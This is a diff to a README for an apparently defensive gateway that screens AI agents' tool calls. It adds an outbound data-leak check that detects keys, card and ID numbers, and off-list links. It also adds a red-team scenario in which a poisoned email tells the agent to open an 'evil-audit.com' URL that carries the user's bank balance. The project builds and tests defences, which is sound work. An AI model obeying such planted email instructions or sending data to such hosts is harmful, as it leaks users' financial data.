@@ -8,6 +8,19 @@ built for agents.
 
 ## Status
 
+**M8: outbound data-leak checks (DLP).** M9 checks what comes IN to the agent; M8
+checks what goes OUT. Right after the M6 rules (and before M7 parks a call for a
+person), `dlp.scan` walks every value in the tool call's arguments, nested ones and
+numbers too, and looks for: known key shapes (`ghp_`, `AKIA`, `sk-`, private key
+headers, ...) plus Shannon entropy above 4.0 on 20+ character key-like words; card
+numbers (regex + Luhn); Aadhaar (regex, first digit 2-9, + Verhoeff); the tax PAN card
+(regex); and links whose host is not on `dlp: allowed_url_hosts` in `policies.yaml`
+(exact host or a real sub-site, so `tatapower.com.evil.io` is blocked). Any finding:
+403 with JSON-RPC code -32008, trace reason `dlp`, and the trace stores the arguments
+with each finding swapped for `[REDACTED:kind]`. A new red-team scenario, `leak_link`,
+has a poisoned email ask the agent to open `https://evil-audit.com/verify?d=<balance>`.
+`ASG_DLP_SCAN=false` turns M8 off (for experiments only).
+
 **M9 part 2: the LLM judge, one email at a time, and the results table.** Tier 3 is an
 LLM judge (`LLMJudge`) for the unsure middle (classifier score between 0.1 and 0.9). It
 is your local Ollama model (`qwen2.5:7b`, free, no key), gets no tools, reads the text
@@ -121,8 +134,9 @@ src/asg/pins.py     M5: fingerprint(), check_tool(), safe_menu(), looks_suspicio
 src/asg/policy.py   M6: Rule, PolicyFile, load_policy(), condition_matches(), evaluate()
 src/asg/limits.py   M6 part 2: TokenBucket, the two Lua scripts, Limiter (speed + daily money)
 src/asg/approvals.py  M7: ApprovalBox (park, decide, publish, events), approve/deny, live feed
+src/asg/dlp.py      M8: find_secrets(), find_ids() (Luhn, Verhoeff, PAN), find_leak_links(), scan(), redact()
 src/asg/injection.py  M9: normalize(), rules_check(), HuggingFaceClassifier, LLMJudge, Detector, spotlight(), Guard
-policies.yaml       M6: the rules (an allow list; default deny)
+policies.yaml       M6: the rules (an allow list; default deny); M8: the link host allow-list
 src/asg/demo/       M3 demo MCP servers: bank.py, mail.py, web.py, plus emails.py (the poison);
                     http.py (M4) runs them over real HTTP on 9001-9003
 src/asg/agent/      M3 victim agent: llm.py (Claude client), open_llm.py (Ollama/Groq client),
